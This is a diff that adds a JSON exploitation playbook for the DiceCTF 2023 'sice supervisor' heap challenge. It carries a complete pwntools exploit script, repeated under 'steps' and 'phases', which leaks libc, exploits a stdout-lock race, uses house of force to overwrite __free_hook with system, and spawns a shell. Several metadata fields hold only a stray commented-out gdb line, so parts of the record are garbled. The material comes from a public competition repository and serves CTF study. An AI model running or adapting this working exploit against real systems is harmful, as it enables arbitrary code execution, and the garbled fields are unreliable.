@@ -1,0 +1,154 @@
+{
+  "id": "dicegang-dicectf-2023-challenges-11d37aede01d",
+  "technique_id": "TECH-214D7A8ABD824602",
+  "name": "sice supervisor",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "heap_exploitation",
+  "platform": "Dicectf 2023 Challenges",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "#p = gdb.debug(path, ''' #    c #''', api=True, aslr=True)",
+  "concept": "#p = gdb.debug(path, ''' #    c #''', api=True, aslr=True)",
+  "objective": "Use the documented sice supervisor script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "sice supervisor",
+    "binary_exploitation"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "DiceGang/dicectf-2023-challenges",
+    "url": "https://github.com/DiceGang/dicectf-2023-challenges/blob/938afcc0a09a2bebedd5d1c18d13b363ff1d54c7/pwn/sice-supervisor/exploit.py",
+    "author": "DiceGang",
+    "license": "not stated",
+    "path": "pwn/sice-supervisor/exploit.py",
+    "commit": "938afcc0a09a2bebedd5d1c18d13b363ff1d54c7",
+    "retrieved_at": "2026-11-26T15:12:07.314873+00:00",
+    "content_sha256": "be25ec15f379bd3ba7edbea9eb437cdce506ff4db92fe5265066164b1fa31218",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "5264716da8cba3c8818a87b1f18b9e194d88d60692815af20de3b8ae8d5ad523",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/DiceGang/dicectf-2023-challenges/blob/938afcc0a09a2bebedd5d1c18d13b363ff1d54c7/pwn/sice-supervisor/exploit.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/DiceGang/dicectf-2023-challenges/blob/938afcc0a09a2bebedd5d1c18d13b363ff1d54c7/pwn/sice-supervisor/exploit.py"
+  ],
+  "source_repository": "DiceGang/dicectf-2023-challenges",
+  "author": "DiceGang",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T15:12:07.314930+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "sice supervisor",
+      "binary_exploitation"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "#p = gdb.debug(path, ''' #    c #''', api=True, aslr=True)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sice-supervisor",
+      "phase": "exploitation",
+      "title": "sice supervisor",
+      "action": "Run the documented sice supervisor script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import re\nimport sys\nimport time\nfrom pwn import *\n\npath = './sice_supervisor'\nhost = 'localhost'\nport = 3000\n\nlibc = ELF('./libs/libc.so.6')\n\nSLEEP_TIME = 3\n\nif len(sys.argv) > 1:\n    p = process(path, stderr=2)\n    #p = gdb.debug(path, '''\n    #    c\n    #''', api=True, aslr=True)\nelse:\n    p = remote(host, port)\n\ndef numb(num):\n    return str(num).encode('ascii')\n\nCHUNK_SIZE = 1000\n\ndef deploy():\n    p.sendlineafter(b'4. Exit\\n', numb(1))\n\ndef sice(i, data):\n    chunks = [data[i:i+CHUNK_SIZE] for i in range(0, len(data), CHUNK_SIZE)]\n    for c in chunks:\n        p.sendlineafter(b'4. Exit\\n', numb(2), timeout=2)\n        p.sendlineafter(b'Which deet daemon do you want to sice?\\n', numb(i))\n        p.sendafter(b'What do you want to sice?\\n', c)\n\ndef regex(i, regex):\n    if isinstance(regex, str):\n        regex = regex.encode('ascii')\n\n    p.sendlineafter(b'4. Exit\\n', numb(3))\n    p.sendlineafter(b'Which deet daemon do you want to filter?\\n', numb(i))\n    p.sendafter(b\"What's your filter?\\n\", regex)\n\n# FIRST STAGE: obtain heap leak\n\n# create deet daemon 0\ndeploy()\n\n# add deet 0 with unsorted bin size\nsice(0, b'1\\n1500\\n')\n\n# add deet 1 to avoid coalescing between deet 0 chunk and top\nsice(0, b'1\\n24\\n')\n\n# add deet 2 to leak 0x20 tcache address later\n# jk we dont use these lmao\nsice(0, b'1\\n24\\n')\n\n# free deet 0 into unsorted bin and allocate again to place libc address inside\nsice(0, b'2\\n0\\n')\nsice(0, b'1\\n3\\n')\n\n# edit deet 0 to overwrite null byte from arena address (which is super aligned for some reason)\nsice(0, f'3\\n0\\nAAA\\x00\\n'.encode('ascii'))\n\n# get libc leak by printing deet 0\nsice(0, b'4\\n0\\n')\np.recvuntil(b'Viewing deet\\n')\nleak = p.recvuntil(b'\\nDone!\\n', drop=True)\n\n# process leak to obtain arena address\nleak = b'\\x00\\x00\\x00' + leak[3:]\nleak = leak.ljust(8, b'\\x00')\narena = u64(leak)\n#libc.address = arena + (0x7f7b21800000 - 0x7f7b1c000000)\n\nlog.info(f\"arena addr: <REDACTED_FLAG>\")\n#log.info(f\"libc addr:  <REDACTED_FLAG>\")\n\n#p.interactive()\n\n# SECOND STAGE: prepare for house of force by overwriting chunk size\n\n# add deet 3 with size 100000\nsice(0, b'1\\n100000\\n')\n\n# edit deet 3 to add huge string\n# this will be used to fill pipe buffer and lock stdout, allowing for race condition\nstring = 'A' * 99000 + 'B'\nsice(0, f'3\\n3\\n{string}\\x00\\n'.encode('ascii'))\n\n# create new deet 4 which will be adjacent to top of size 0x7d0\nsice(0, b'1\\n1992\\n')\n\n# wait for current sices to finish\ntime.sleep(3 * SLEEP_TIME + 1)\n\n# add expensive-to-compile regex to deet daemon 0\n# this will take ~40 seconds to compile, which gives enough time to bypass the sleep(5)\namount = 1_700_000_000\nregex(0, f'(?:){{{amount}}}')\n\n# viewing deet 3 will trigger regex compilation\n# from here, we can do ~fun race conditions~\nsice(0, b'4\\n3\\n')\nsice(0, b'4\\n3\\n')\n\n# attempt to edit deet 4\n# this will pause on the puts in edit_deet, since stdout is currently locked\n# however, since this is after the bounds check on i, we can trick it into editing with old size\npayload = b'A' * (1600 - 8) + p64(0xfffffffffffffff5)\nsice(0, b'3\\n4\\n%b\\x00\\n' % payload)\n\n# delete deet 4 and replace with smaller chunk\n# this will cause edit to overflow into top size since it is using old larger size\nsice(0, b'2\\n4\\n')\nsice(0, b'1\\n1592\\n')\n\n# THIRD STAGE: house of force over to next arena ptr to leak libc\n\np.recvuntil(b'AAAB')\nlog.info('Entering 3rd stage...')\n\ntop = 0x7f7a54019e30\n#target = top + 0x2000\ntarget = 0x7f7a54000880\n\nsize = ((target - top) % 2**64) - 8\n\n# allocate deet 5 with target size to move top to right before next arena ptr\npayload = b'1\\n%d\\n' % size\nsice(0, payload)\n\n# allocate deet 6 to obtain pointer to libc which we will leak\n# we want this to be pretty large, since we don't want to corrupt what we already have\nsice(0, b'1\\n1784\\n')\n\n# allocate deet 7 to remove largebin entry\nsice(0, b'1\\n1472\\n')\n\n# leak!!!\nsice(0, b'4\\n6\\n')\np.recvuntil(b'Viewing deet\\n')\nleak = p.recvuntil(b'\\nDone!\\n', drop=True)\nleak = leak.ljust(8, b'\\x00')\nlibc.address = u64(leak) - (0x7f5e6c3ebc40 - 0x7f5e6c000000)\n\nlog.info(f\"libc base: <REDACTED_FLAG>\")\n\n# --------------\n# FOURTH STAGE: house of force again to overwrite free hook with system\n# --------------\n\n# create new deet 8 that is adjacent to top for coalesce\nsice(0, b'1\\n168\\n')\n\n# edit deet 3 again since we probably wrote a null byte into it by accident\n#string = 'A' * 99000 + 'B'\n#sice(0, f'3\\n3\\n{string}\\x00\\n'.encode('ascii'))\n\ntime.sleep(1 * SLEEP_TIME + 1)\n\n# regex stuff!\namount = 1_700_000_000\nregex(0, f'(?:){{{amount}}}')\n\n# race condition!\n# we are still using deet 3 for this\nsice(0, b'4\\n3\\n')\nsice(0, b'4\\n3\\n')\n\n# calc house of force size\ntarget = libc.symbols['__free_hook'] - 8\ntop = arena + 0xfd0\nsize = ((target - top) % 2**64) - 8\n\n# attempt to edit deet 8\n# this will pause on the puts in edit_deet, since stdout is currently locked\n# however, since this is after the bounds check on i, we can trick it into editing with old size\npayload = b'/bin/sh\\x00'.ljust((80 - 8), b'B') + p64(size + 8 + libc.symbols['system'])\nsice(0, b'3\\n8\\n%b\\n' % payload)\n\n# delete deet 8 and replace with smaller chunk\n# this will cause edit to overflow into top size since it is using old larger size\nsice(0, b'2\\n8\\n')\nsice(0, b'1\\n72\\n')\n\n# pause until printing unblocks\np.recvuntil(b'AAAB')\n\n# add deet 9 with targeted size\n# this will put top on free hook\npayload = b'1\\n%d\\n' % size\nsice(0, payload)\n\n# free deet 8 to do system(\"/bin/sh\")\nsice(0, b'2\\n8\\n')\n\n# execute commands!!\nsice(0, b'ls')\n\n# add deet 10 with /bin/sh string + overwriting free hook\n#sice(0, b'1\\n72\\n')\n#payload = b'/bin/sh'.ljust(24, b'\\x00')\n#payload += p64(libc.symbols['system'])\n#payload = payload.ljust(72, b'\\x00')\n#sice(0, b'3\\n10\\n%b\\n' % payload)\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "#p = gdb.debug(path, ''' #    c #''', api=True, aslr=True)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "sice-supervisor",
+      "phase": "exploitation",
+      "title": "sice supervisor",
+      "action": "Run the documented sice supervisor script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import re\nimport sys\nimport time\nfrom pwn import *\n\npath = './sice_supervisor'\nhost = 'localhost'\nport = 3000\n\nlibc = ELF('./libs/libc.so.6')\n\nSLEEP_TIME = 3\n\nif len(sys.argv) > 1:\n    p = process(path, stderr=2)\n    #p = gdb.debug(path, '''\n    #    c\n    #''', api=True, aslr=True)\nelse:\n    p = remote(host, port)\n\ndef numb(num):\n    return str(num).encode('ascii')\n\nCHUNK_SIZE = 1000\n\ndef deploy():\n    p.sendlineafter(b'4. Exit\\n', numb(1))\n\ndef sice(i, data):\n    chunks = [data[i:i+CHUNK_SIZE] for i in range(0, len(data), CHUNK_SIZE)]\n    for c in chunks:\n        p.sendlineafter(b'4. Exit\\n', numb(2), timeout=2)\n        p.sendlineafter(b'Which deet daemon do you want to sice?\\n', numb(i))\n        p.sendafter(b'What do you want to sice?\\n', c)\n\ndef regex(i, regex):\n    if isinstance(regex, str):\n        regex = regex.encode('ascii')\n\n    p.sendlineafter(b'4. Exit\\n', numb(3))\n    p.sendlineafter(b'Which deet daemon do you want to filter?\\n', numb(i))\n    p.sendafter(b\"What's your filter?\\n\", regex)\n\n# FIRST STAGE: obtain heap leak\n\n# create deet daemon 0\ndeploy()\n\n# add deet 0 with unsorted bin size\nsice(0, b'1\\n1500\\n')\n\n# add deet 1 to avoid coalescing between deet 0 chunk and top\nsice(0, b'1\\n24\\n')\n\n# add deet 2 to leak 0x20 tcache address later\n# jk we dont use these lmao\nsice(0, b'1\\n24\\n')\n\n# free deet 0 into unsorted bin and allocate again to place libc address inside\nsice(0, b'2\\n0\\n')\nsice(0, b'1\\n3\\n')\n\n# edit deet 0 to overwrite null byte from arena address (which is super aligned for some reason)\nsice(0, f'3\\n0\\nAAA\\x00\\n'.encode('ascii'))\n\n# get libc leak by printing deet 0\nsice(0, b'4\\n0\\n')\np.recvuntil(b'Viewing deet\\n')\nleak = p.recvuntil(b'\\nDone!\\n', drop=True)\n\n# process leak to obtain arena address\nleak = b'\\x00\\x00\\x00' + leak[3:]\nleak = leak.ljust(8, b'\\x00')\narena = u64(leak)\n#libc.address = arena + (0x7f7b21800000 - 0x7f7b1c000000)\n\nlog.info(f\"arena addr: <REDACTED_FLAG>\")\n#log.info(f\"libc addr:  <REDACTED_FLAG>\")\n\n#p.interactive()\n\n# SECOND STAGE: prepare for house of force by overwriting chunk size\n\n# add deet 3 with size 100000\nsice(0, b'1\\n100000\\n')\n\n# edit deet 3 to add huge string\n# this will be used to fill pipe buffer and lock stdout, allowing for race condition\nstring = 'A' * 99000 + 'B'\nsice(0, f'3\\n3\\n{string}\\x00\\n'.encode('ascii'))\n\n# create new deet 4 which will be adjacent to top of size 0x7d0\nsice(0, b'1\\n1992\\n')\n\n# wait for current sices to finish\ntime.sleep(3 * SLEEP_TIME + 1)\n\n# add expensive-to-compile regex to deet daemon 0\n# this will take ~40 seconds to compile, which gives enough time to bypass the sleep(5)\namount = 1_700_000_000\nregex(0, f'(?:){{{amount}}}')\n\n# viewing deet 3 will trigger regex compilation\n# from here, we can do ~fun race conditions~\nsice(0, b'4\\n3\\n')\nsice(0, b'4\\n3\\n')\n\n# attempt to edit deet 4\n# this will pause on the puts in edit_deet, since stdout is currently locked\n# however, since this is after the bounds check on i, we can trick it into editing with old size\npayload = b'A' * (1600 - 8) + p64(0xfffffffffffffff5)\nsice(0, b'3\\n4\\n%b\\x00\\n' % payload)\n\n# delete deet 4 and replace with smaller chunk\n# this will cause edit to overflow into top size since it is using old larger size\nsice(0, b'2\\n4\\n')\nsice(0, b'1\\n1592\\n')\n\n# THIRD STAGE: house of force over to next arena ptr to leak libc\n\np.recvuntil(b'AAAB')\nlog.info('Entering 3rd stage...')\n\ntop = 0x7f7a54019e30\n#target = top + 0x2000\ntarget = 0x7f7a54000880\n\nsize = ((target - top) % 2**64) - 8\n\n# allocate deet 5 with target size to move top to right before next arena ptr\npayload = b'1\\n%d\\n' % size\nsice(0, payload)\n\n# allocate deet 6 to obtain pointer to libc which we will leak\n# we want this to be pretty large, since we don't want to corrupt what we already have\nsice(0, b'1\\n1784\\n')\n\n# allocate deet 7 to remove largebin entry\nsice(0, b'1\\n1472\\n')\n\n# leak!!!\nsice(0, b'4\\n6\\n')\np.recvuntil(b'Viewing deet\\n')\nleak = p.recvuntil(b'\\nDone!\\n', drop=True)\nleak = leak.ljust(8, b'\\x00')\nlibc.address = u64(leak) - (0x7f5e6c3ebc40 - 0x7f5e6c000000)\n\nlog.info(f\"libc base: <REDACTED_FLAG>\")\n\n# --------------\n# FOURTH STAGE: house of force again to overwrite free hook with system\n# --------------\n\n# create new deet 8 that is adjacent to top for coalesce\nsice(0, b'1\\n168\\n')\n\n# edit deet 3 again since we probably wrote a null byte into it by accident\n#string = 'A' * 99000 + 'B'\n#sice(0, f'3\\n3\\n{string}\\x00\\n'.encode('ascii'))\n\ntime.sleep(1 * SLEEP_TIME + 1)\n\n# regex stuff!\namount = 1_700_000_000\nregex(0, f'(?:){{{amount}}}')\n\n# race condition!\n# we are still using deet 3 for this\nsice(0, b'4\\n3\\n')\nsice(0, b'4\\n3\\n')\n\n# calc house of force size\ntarget = libc.symbols['__free_hook'] - 8\ntop = arena + 0xfd0\nsize = ((target - top) % 2**64) - 8\n\n# attempt to edit deet 8\n# this will pause on the puts in edit_deet, since stdout is currently locked\n# however, since this is after the bounds check on i, we can trick it into editing with old size\npayload = b'/bin/sh\\x00'.ljust((80 - 8), b'B') + p64(size + 8 + libc.symbols['system'])\nsice(0, b'3\\n8\\n%b\\n' % payload)\n\n# delete deet 8 and replace with smaller chunk\n# this will cause edit to overflow into top size since it is using old larger size\nsice(0, b'2\\n8\\n')\nsice(0, b'1\\n72\\n')\n\n# pause until printing unblocks\np.recvuntil(b'AAAB')\n\n# add deet 9 with targeted size\n# this will put top on free hook\npayload = b'1\\n%d\\n' % size\nsice(0, payload)\n\n# free deet 8 to do system(\"/bin/sh\")\nsice(0, b'2\\n8\\n')\n\n# execute commands!!\nsice(0, b'ls')\n\n# add deet 10 with /bin/sh string + overwriting free hook\n#sice(0, b'1\\n72\\n')\n#payload = b'/bin/sh'.ljust(24, b'\\x00')\n#payload += p64(libc.symbols['system'])\n#payload = payload.ljust(72, b'\\x00')\n#sice(0, b'3\\n10\\n%b\\n' % payload)\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools",
+    "gdb"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T15:12:08.126135+00:00",
+  "updated_at": "2026-11-26T15:12:08.126154+00:00"
+}
